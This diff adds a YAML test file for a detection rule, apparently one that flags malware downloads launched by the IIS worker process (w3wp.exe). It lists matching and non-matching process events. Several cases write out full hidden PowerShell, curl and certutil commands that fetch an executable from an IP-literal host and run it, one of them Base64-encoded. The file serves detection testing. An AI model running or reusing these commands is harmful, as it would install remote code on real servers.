@@ -1,0 +1,87 @@
+rule: protokol-client-nemesiis-windows-iis-delivery.yml
+cases:
+  - name: round-1 Invoke-WebRequest stager from w3wp.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell -NoP -NonInteractive -W Hidden -c "$ProgressPreference='SilentlyContinue';$u='http://151.243.11.249:55375/dRWRhAWAKmN9QL0vDjky/';if([Environment]::Is64BitOperatingSystem){$u+='w64'}else{$u+='w32'};$f=Join-Path $env:TEMP '3ff9ea49.exe';iwr $u -OutFile $f -UseBasicParsing -ErrorAction Stop;Start-Process $f -WindowStyle Hidden;Write-Output 'OK22d365'"
+  - name: EncodedCommand stager (URL hidden in Base64) from w3wp.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell -NoP -NonInteractive -W Hidden -E JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsA
+  - name: curl.exe fetch of the w32 path from w3wp.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\curl.exe
+      CommandLine: curl.exe -s -o "C:\Windows\TEMP\3ff9ea49.exe" http://151.243.11.249:55375/dRWRhAWAKmN9QL0vDjky/w32
+  - name: cmd /c curl.exe fetch as sent in the X-Cmd header (w3wp.exe starts cmd.exe)
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd /c curl.exe -s -o "%TEMP%\3ff9ea49.exe" http://151.243.11.249:55375/dRWRhAWAKmN9QL0vDjky/w32 & start "" /b /d "%TEMP%" "%TEMP%\3ff9ea49.exe"
+  - name: cmd /c recon from w3wp.exe (process-list check) stays quiet
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd /c tasklist /fo csv /nh | findstr /i "3ff9ea49.exe"
+  - name: cmd /c certutil fetch of the w32 path from w3wp.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd /c certutil -urlcache -split -f "http://151.243.11.249:53483/LnXBCVesmhZPwKUQgyDB/w32" "%TEMP%\431248f5.exe" & start "" /b /d "%TEMP%" "%TEMP%\431248f5.exe"
+  - name: port-80 fallback URL without a port number
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd /c certutil -urlcache -split -f "http://151.243.11.249/LnXBCVesmhZPwKUQgyDB/w32" "%TEMP%\431248f5.exe"
+  - name: Defender detection read-back from w3wp.exe
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\cmd.exe
+      CommandLine: cmd /c powershell -NoP -c "$d=Get-MpThreatDetection | Sort-Object InitialDetectionTime -Descending | Select-Object -First 3" > C:\Windows\Temp\dd1.txt 2>&1
+  - name: mixed-case hidden switch
+    expect: true
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Program Files\PowerShell\7\pwsh.exe
+      CommandLine: pwsh -noninteractive -w hidden -c "iwr http://198.51.100.7:8080/aaaaaaaaaaaaaaaaaaaa/w64"
+  - name: same stager started from an interactive shell, not IIS
+    expect: false
+    note: the rule needs the IIS worker as parent
+    event:
+      ParentImage: C:\Windows\explorer.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell -NoP -NonInteractive -W Hidden -c "iwr http://151.243.11.249:55375/dRWRhAWAKmN9QL0vDjky/w32"
+  - name: w3wp.exe starting PowerShell for a visible health check
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -File C:\inetpub\scripts\health.ps1
+  - name: w3wp.exe child fetching a hostname URL with a 20-character path
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\curl.exe
+      CommandLine: curl.exe -s -o C:\inetpub\temp\pkg.zip https://downloads.example.com/abcdefghijklmnopqrst/pkg.zip
+  - name: w3wp.exe child fetching an IP-literal URL with a 19-character path segment
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\inetsrv\w3wp.exe
+      Image: C:\Windows\System32\curl.exe
+      CommandLine: curl.exe -s http://192.0.2.10:8080/abcdefghijklmnopqrs/status
+  - name: Defender status read by an administrator outside IIS
+    expect: false
+    event:
+      ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell -c Get-MpThreatDetection
